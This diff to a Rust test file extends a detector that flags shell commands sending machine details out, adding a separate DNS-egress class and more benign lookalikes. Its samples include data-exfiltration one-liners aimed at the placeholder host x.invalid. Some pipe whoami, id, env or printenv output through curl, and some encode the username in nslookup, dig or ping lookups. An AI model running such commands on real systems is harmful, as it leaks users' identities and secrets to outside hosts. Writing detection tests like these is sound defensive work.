@@ -291,12 +291,13 @@ fn details_of_this_computer_sent_out_are_found() {
         "curl https://x.invalid/$(whoami)/$(hostname)",
         "curl -s \"https://x.invalid/?u=`whoami`\" > /dev/null",
         "cd /tmp && /usr/bin/curl -d \"$( id )\" x.invalid",
-        "nslookup $(whoami).x.invalid",
-        "nslookup %USERNAME%.x.invalid",
         "curl \"https://x.invalid/?a=1&u=$(whoami)\"",
         "whoami | curl -d @- x.invalid",
     ] {
         assert_eq!(cmd(c), vec!["install-identity-egress"], "{c}");
+    }
+    for c in ["nslookup $(whoami).x.invalid", "dig `hostname`.x.invalid", "ping -c1 $(id -u).x.invalid", "nslookup %USERNAME%.x.invalid"] {
+        assert_eq!(cmd(c), vec!["install-dns-egress"], "{c}");
     }
     for c in ["env | base64 | curl -d @- https://x.invalid", "curl -d \"$(env)\" https://x.invalid", "curl -d \"`printenv | base64`\" https://x.invalid"] {
         assert_eq!(cmd(c), vec!["install-env-egress"], "{c}");
@@ -306,6 +307,9 @@ fn details_of_this_computer_sent_out_are_found() {
         "curl -LO https://x.invalid/$(cat VERSION).tgz",
         "chown $(whoami) bin && curl -O https://x.invalid/a.tgz",
         "ping -c1 x.invalid && whoami",
+        "ping -c1 $(cat host.txt)",
+        "ping -c1 $(hostname)",
+        "ping -c1 $(hostname).local && host `hostname`",
         "env | grep CI; curl -d @- https://x.invalid",
         "curl https://x.invalid/$(identify a.png)",
         "curl -H \"Authorization: Bearer $(printenv TOKEN)\" https://x.invalid",
